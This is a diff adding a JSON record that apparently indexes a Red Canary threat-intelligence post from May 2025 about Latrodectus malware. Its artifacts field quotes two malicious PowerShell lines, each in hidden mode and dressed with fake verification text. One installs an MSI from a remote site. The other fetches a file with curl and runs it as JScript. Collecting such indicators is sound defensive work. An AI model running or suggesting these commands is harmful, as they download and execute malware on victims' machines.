@@ -1,0 +1,28 @@
+{
+ "id": "2025-05-22-red-canary-intelligence-insights-may-2025",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Intelligence Insights: May 2025",
+ "url": "https://redcanary.com/blog/threat-intelligence/intelligence-insights-may-2025/",
+ "published": "2025-05-22",
+ "summary": "Amber Albatross continues its reign and Latrodectus crawls into the top 10 in this month's edition of Intelligence Insights",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'PowerShell.exe' -WindowStyle Hidden -Command '$i = New-Object -ComObject WindowsInstaller.Installer;$i.UILevel = 2;$i.InstallProduct('https://rgbw.live/','')'; Browser check identificate: 8006powershell -WindowStyle Hidden -Command '$i = New-Object -ComObject Wind",
+   "program": "powershell.exe",
+   "section": "Latrodectus behavior to look out for"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -Command '$f=Join-Path $env:TEMP 'car.txt'; curl.exe -s 'http://lygpt.live/d/' -o $f; Start-Process -WindowStyle Hidden -FilePath 'cscript.exe' -ArgumentList '//E:jscript',$f' # ✔ ''Cloud Verification ID: 1090''",
+   "program": "powershell.exe",
+   "section": "Latrodectus behavior to look out for"
+  }
+ ]
+}
